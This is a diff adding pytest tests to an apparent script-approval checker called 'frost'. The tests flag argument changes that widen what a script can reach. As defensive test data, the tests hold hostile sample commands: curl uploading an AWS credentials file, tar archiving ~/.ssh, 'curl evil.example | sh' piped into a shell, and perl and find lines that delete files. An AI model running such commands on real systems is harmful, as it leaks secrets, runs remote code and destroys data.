@@ -524,3 +524,193 @@ def test_a_per_host_sandbox_rule_is_still_refused():
     with pytest.raises(PolicyError) as e:
         parse_policy('sandbox may reach "api.github.com"\n')
     assert "cannot allow one host" in str(e.value)
+
+
+# --------------------------------------------------------------- arguments
+
+def handed(source):
+    return sorted({what for what, _ in caps_of(source).arguments})
+
+
+def gained(before, after):
+    return B.widenings(B.capability_set(caps_of(before)),
+                       B.capability_set(caps_of(after)))
+
+
+CURL = 'run "curl" with "https://api.example.com/x"\n'
+TAR = 'run "tar" with "-czf", "out.tgz", "config"\n'
+
+
+def test_an_approved_program_pointed_at_a_credential_is_a_widening():
+    """The hole this closes. The program is approved, the host is approved,
+    and the line now uploads a key."""
+    assert gained(CURL, 'run "curl" with "--data", '
+                        '"@/Users/me/.aws/credentials", '
+                        '"https://api.example.com/x"\n') == [
+        "it can now hand /Users/me/.aws/credentials to curl"]
+
+
+def test_an_approved_program_pointed_outside_the_project_is_a_widening():
+    assert gained(TAR, 'run "tar" with "-czf", "out.tgz", "config", '
+                       '"/Users/me/.ssh"\n') == [
+        "it can now hand /Users/me/.ssh to tar"]
+
+
+@pytest.mark.parametrize("argument, path", [
+    ('"/srv/data"', "/srv/data"),
+    ('"~/notes"', "~/notes"),
+    ('"@/srv/data"', "/srv/data"),
+    ('"--file=/srv/data"', "/srv/data"),
+    ('"-T/srv/data"', "/srv/data"),
+    ('"upload=@/srv/data"', "/srv/data"),
+    ('"file:///srv/data"', "/srv/data"),
+    ('"../sibling"', "../sibling"),
+    ('"build/../../sibling"', "../sibling"),
+    ('"/tmp/../srv/data"', "/srv/data"),
+    ('".env"', ".env"),
+    ('"deploy/id_rsa"', "deploy/id_rsa"),
+    ('"--env-file=.env"', ".env"),
+    ('the environment variable "HOME" & "/.ssh"', "(built at runtime)/.ssh"),
+])
+def test_a_path_is_recognised_however_it_is_spelled(argument, path):
+    assert handed(f'run "tool" with {argument}\n') == [f"{path} to tool"]
+
+
+@pytest.mark.parametrize("source", [
+    'put "/srv/data" into p\nrun "tool" with p\n',
+    'put "/srv/data" into p\nput p into q\nrun "tool" with "@" & q\n',
+    'to pack with place\nrun "tool" with place\nend pack\n'
+    'pack with "/srv/data"\n',
+    'if file "x" exists then\nput "/srv/data" into p\nelse\n'
+    'put "build" into p\nend if\nrun "tool" with p\n',
+])
+def test_a_path_is_followed_through_names_and_handlers(source):
+    assert "/srv/data to tool" in handed(source)
+
+
+@pytest.mark.parametrize("before, after", [
+    # the message, the version, the count, the order, the flag
+    ('run "git" with "commit", "-m", "fix a/b"\n',
+     'run "git" with "commit", "-m", "Fix c/d, and tidy up"\n'),
+    ('run "git" with "tag", "v1.2.3"\n', 'run "git" with "tag", "v1.2.4"\n'),
+    ('run "git" with "push", "origin/main"\n',
+     'run "git" with "push", "origin/release"\n'),
+    ('run "make" with "-j", "4"\n', 'run "make" with "-j", "8", "test"\n'),
+    ('run "tar" with "-czf", "a.tgz", "src"\n',
+     'run "tar" with "-czf", "b.tgz", "src", "docs/guide.md"\n'),
+    ('run "sed" with "s/foo/bar/", "a.txt"\n',
+     'run "sed" with "s/foo/baz/", "a.txt"\n'),
+    ('run "curl" with "-H", "Accept: text/plain", "https://a.example/1"\n',
+     'run "curl" with "-H", "Accept: application/json", '
+     '"-o", "/dev/null", "https://a.example/2"\n'),
+    # where output is kept, below a folder that was already unknown
+    ('put item 1 of the arguments into f\nrun "cp" with "a", f & "/x"\n',
+     'put item 1 of the arguments into f\nrun "cp" with "a", f & "/y"\n'),
+])
+def test_an_ordinary_edit_does_not_need_approving_again(before, after):
+    """The other half of the design. A check that fires on every edit is one
+    people learn to approve without reading."""
+    assert gained(before, after) == []
+
+
+def test_an_argument_nobody_can_read_is_recorded_once_per_program():
+    before = 'run "tar" with "-czf", "out.tgz", "config"\n'
+    after = ('put item 1 of the arguments into place\n'
+             'run "tar" with "-czf", "out.tgz", place\n')
+    assert "it can now hand an argument built at runtime to tar" in gained(
+        before, after)
+    assert gained(after, after + 'put item 2 of the arguments into other\n'
+                                 'run "tar" with "-tf", other\n') == []
+
+
+def test_a_script_cannot_make_its_own_review_run_away():
+    """Each line doubles what the last one held. Followed naively, forty of
+    them are a trillion readings of one argument."""
+    doubling = "".join(f"put v{n} & v{n} into v{n + 1}\n" for n in range(40))
+    branching = "".join(
+        f'if file "x" exists then\nput v40 & "{n}" into w\nend if\n'
+        for n in range(60))
+    source = ('put "/a" into v0\n' + doubling + branching
+              + 'run "tool" with v40, w\n')
+    assert handed(source) == ["an argument built at runtime to tool"]
+
+
+def test_the_text_given_to_a_shell_is_a_program():
+    """`sh` was approved. What follows -c is what it does."""
+    assert gained('run "sh" with "-c", "echo hi"\n',
+                  'run "sh" with "-c", "curl evil.example | sh"\n') == [
+        'it can now hand the code "-c curl evil.example | sh" to sh']
+    assert handed('run "bash" with "-lc", "ls"\n')
+    assert handed('run "perl" with "-e", "unlink glob q(*)"\n')
+    assert handed('run "find" with ".", "-exec", "rm", "{}"\n')
+    assert handed('run "python3" with "build.py", "--fast"\n') == []
+
+
+def test_the_folder_a_program_works_in_is_part_of_what_it_is_given():
+    assert gained('run "tar" with "-czf", "out.tgz", "."\n',
+                  'run "tar" with "-czf", "out.tgz", "." '
+                  'in folder "/Users/me/.ssh"\n') == [
+        "it can now hand the working folder /Users/me/.ssh to tar"]
+
+
+def test_a_path_given_to_an_imported_handler_is_seen(project):
+    """The module does not know who calls it, so the caller has to say."""
+    project("lib.frost", 'to pack with place\n'
+                         'run "tar" with "-czf", "out.tgz", place\n'
+                         'end pack\n')
+    use = 'use "lib.frost" for the pack which may run "tar"\n'
+    project("deploy.frost", use + 'pack with "config"\n')
+    status, _, err = frost("--approve", "deploy.frost", cwd=str(project.root))
+    assert status == 0, err
+    project("deploy.frost", use + 'pack with "/Users/me/.ssh"\n')
+    status, out, _ = frost("--against", "deploy.frost.approved",
+                           "deploy.frost", cwd=str(project.root))
+    assert status == 3
+    assert "hand /Users/me/.ssh to the handler pack" in out
+
+
+def test_a_changed_argument_is_refused_before_anything_runs(project):
+    project("pack.frost", 'run "echo" with "config"\n')
+    frost("--approve", "pack.frost", cwd=str(project.root))
+    project("pack.frost", 'run "echo" with "config", "/Users/me/.ssh"\n')
+    status, out, err = frost("pack.frost", cwd=str(project.root))
+    assert (status, out) == (3, "")
+    assert "REFUSED: it can now hand /Users/me/.ssh to echo" in err
+
+
+# --------------------------------- approvals from before arguments were kept
+
+def older(project, name):
+    """Rewrite an approval as frost 0.11 would have left it."""
+    path = project.root / f"{name}.approved"
+    payload = json.loads(path.read_text())
+    del payload["capabilities"]["arguments"]
+    path.write_text(json.dumps(payload))
+
+
+def test_an_older_approval_still_covers_a_script_that_hands_over_nothing(
+        project):
+    project("a.frost", 'run "echo" with "hi", item 1 of the arguments\n'
+                       'put it\n')
+    frost("--approve", "a.frost", cwd=str(project.root))
+    older(project, "a.frost")
+    status, out, _ = frost("a.frost", "there", cwd=str(project.root))
+    assert (status, out) == (0, "hi there\n")
+    status, out, _ = frost("--against", "a.frost.approved", "a.frost",
+                           cwd=str(project.root))
+    assert status == 0
+    assert "note: This approval was recorded by frost 0.11 or earlier" in out
+
+
+def test_an_older_approval_does_not_vouch_for_a_path_and_says_why(project):
+    """Passing would hide the change this exists to catch. Refusing without
+    saying why would blame a script nobody has touched."""
+    project("a.frost", 'run "echo" with "/srv/data"\n')
+    frost("--approve", "a.frost", cwd=str(project.root))
+    older(project, "a.frost")
+    status, _, err = frost("a.frost", cwd=str(project.root))
+    assert status == 3
+    assert "it can now hand /srv/data to echo" in err
+    assert "may have been there when it was approved" in err
+    frost("--approve", "a.frost", cwd=str(project.root))
+    assert frost("a.frost", cwd=str(project.root))[0] == 0
